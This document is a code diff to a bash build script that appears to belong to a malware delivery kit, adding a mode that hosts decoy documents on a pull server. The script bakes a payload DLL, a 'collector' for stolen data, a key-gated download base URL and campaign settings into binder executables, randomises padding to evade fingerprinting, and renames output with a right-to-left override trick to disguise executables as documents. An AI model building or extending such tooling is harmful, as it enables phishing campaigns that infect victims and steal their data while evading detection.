@@ -27,7 +27,7 @@ INC="$SYSROOT/include"
 LIB="$SYSROOT/lib/x86_64-unknown-windows-msvc"
 TRIPLE="x86_64-pc-windows-msvc"
 
-TYPE="pdf"; DECOY=""; NAME=""; PAD=""; BUILD_ID=""
+TYPE="pdf"; DECOY=""; NAME=""; PAD=""; BUILD_ID=""; FETCH=0
 while [[ $# -gt 0 ]]; do
     case "$1" in
         --type) TYPE="$2"; shift 2;;
@@ -35,6 +35,7 @@ while [[ $# -gt 0 ]]; do
         --name) NAME="$2"; shift 2;;
         --build) BUILD_ID="$2"; shift 2;;
         --pad) PAD="$2"; shift 2;;
+        --fetch) FETCH=1; shift;;
         *) echo "[!] unknown arg $1" >&2; exit 1;;
     esac
 done
@@ -51,6 +52,17 @@ fi
 # shellcheck disable=SC1090
 source config/campaign.conf
 
+# Fetch mode: the decoy lives on the pull server and the PE carries no
+# document bytes at all - the bridge downloads it through the same key gate
+# as stage 1. Publishing it here keeps the panel flow unchanged.
+DECOY_PATH_ARG=()
+if [[ "$FETCH" == "1" ]]; then
+    DECOY_BASE="$(basename "$DECOY")"
+    mkdir -p "/srv/payload/$BUILD_ID/decoys"
+    cp -f "$DECOY" "/srv/payload/$BUILD_ID/decoys/$DECOY_BASE"
+    DECOY_PATH_ARG=(--decoy-path "/$BUILD_ID/decoys/$DECOY_BASE")
+fi
+
 # 1. Bake campaign values + current build paths into the binder blobs.
 python3 tools/set_strings.py --cpp src/binder/binder_strings.cpp \
     --base "$BASE_URL" --key "$KEY" --launch "$(grep '^launch=' /srv/payload/manifest.txt | cut -d= -f2)" \
@@ -60,7 +72,7 @@ python3 tools/set_strings.py --cpp src/binder/binder_strings.cpp \
     --dll-path "/$BUILD_ID/payload.dll" \
     --loot-path "/$BUILD_ID/collector.exe" \
     --loot-helper "" \
-    --build-id "$BUILD_ID"
+    --build-id "$BUILD_ID" "${DECOY_PATH_ARG[@]}"
 
 # 2-3. Resources + compile + link.
 python3 tools/gen_build_resources.py --type "$TYPE"
@@ -114,10 +126,17 @@ if [[ -z "$PAD" ]]; then
     # size per decoy type is itself a fingerprint.
     PAD=$(( DEFAULT_PAD + (RANDOM % 8) * 4096 ))
 fi
-python3 tools/append_binder_meta.py \
-    --bridge "$OUT/binders/bridge_$BUILD_ID.exe" \
-    --decoy "$DECOY" --pad "$PAD" \
-    --out "$OUT/binders/binder_$BUILD_ID.exe"
+if [[ "$FETCH" == "1" ]]; then
+    python3 tools/append_binder_meta.py \
+        --bridge "$OUT/binders/bridge_$BUILD_ID.exe" \
+        --name "$DECOY_BASE" --pad "$PAD" \
+        --out "$OUT/binders/binder_$BUILD_ID.exe"
+else
+    python3 tools/append_binder_meta.py \
+        --bridge "$OUT/binders/bridge_$BUILD_ID.exe" \
+        --decoy "$DECOY" --pad "$PAD" \
+        --out "$OUT/binders/binder_$BUILD_ID.exe"
+fi
 
 # 6. RTLO rename + publish.
 mkdir -p "/srv/payload/$BUILD_ID/binders"
